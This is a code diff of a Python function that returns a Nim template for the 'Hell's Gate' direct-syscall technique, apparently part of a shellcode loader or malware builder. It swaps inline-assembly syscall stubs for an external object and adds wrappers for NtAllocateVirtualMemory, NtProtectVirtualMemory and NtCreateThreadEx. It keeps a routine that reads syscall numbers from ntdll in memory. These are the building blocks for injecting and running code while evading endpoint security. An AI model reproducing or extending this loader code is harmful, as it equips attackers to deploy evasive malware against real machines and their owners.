@@ -1,36 +1,43 @@
-
 def hells_gate():
     return """
-proc ft_hell_syscall0(sysId: uint32): uint32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rcx, %rax
-        syscall
-        ret
-    \"\"\"
 
-proc ft_hell_syscall1(sysId: uint32, arg1: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10
-        mov %rcx, %rax
-        syscall
-        ret
-    \"\"\"
+{.passC:"-masm=intel".}
+{.passL: "modules/hellcall.obj".}
 
-proc ft_hell_syscall2(sysId: uint32, arg1: pointer, arg2: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10    
-        mov %rcx, %rax    
-        syscall
-        ret
-    \"\"\"
+var NtAllocateVirtualMemorySSN* {.exportc.}: uint32
+var NtProtectVirtualMemorySSN* {.exportc.}: uint32
+var NtCreateThreadExSSN* {.exportc.}: uint32
 
-proc ft_hell_syscall3(sysId: uint32, arg1: pointer, arg2: pointer, arg3: pointer): int32 {.asmNoStackFrame.} =
-    asm \"\"\"
-        mov %rdx, %r10    
-        mov %rcx, %rax   
-        syscall
-        ret
-    \"\"\"
+proc ft_NtAllocateVirtualMemory(
+    processHandle: HANDLE,
+    baseAddress: ptr PVOID,
+    zeroBits: ULONG_PTR,
+    regionSize: ptr SIZE_T,
+    allocationType: ULONG,
+    protect: ULONG
+): NTSTATUS {.cdecl, importc.}
+
+proc ft_NtProtectVirtualMemory(
+    processHandle: HANDLE,
+    baseAddress: ptr pointer,
+    regionSize: ptr SIZE_T,
+    newProtect: ULONG,
+    oldProtect: ptr ULONG
+): NTSTATUS {.cdecl, importc.}
+
+proc ft_NtCreateThreadEx(
+    hThread: ptr HANDLE,
+    desiredAccess: ULONG,
+    objAttr: pointer,
+    processHandle: HANDLE,
+    startRoutine: pointer,
+    argument: pointer,
+    createFlags: ULONG,
+    zeroBits: SIZE_T,
+    stackSize: SIZE_T,
+    maxStackSize: SIZE_T,
+    attrList: pointer
+): NTSTATUS {.cdecl, importc.}
 
 proc ft_get_syscall_id(ft_func: string): uint32 =
     # Récupérer le module ntdll.dll chargé en mémoire
@@ -63,4 +70,3 @@ proc ft_get_syscall_id(ft_func: string): uint32 =
 
     return syscall_id
     """
-
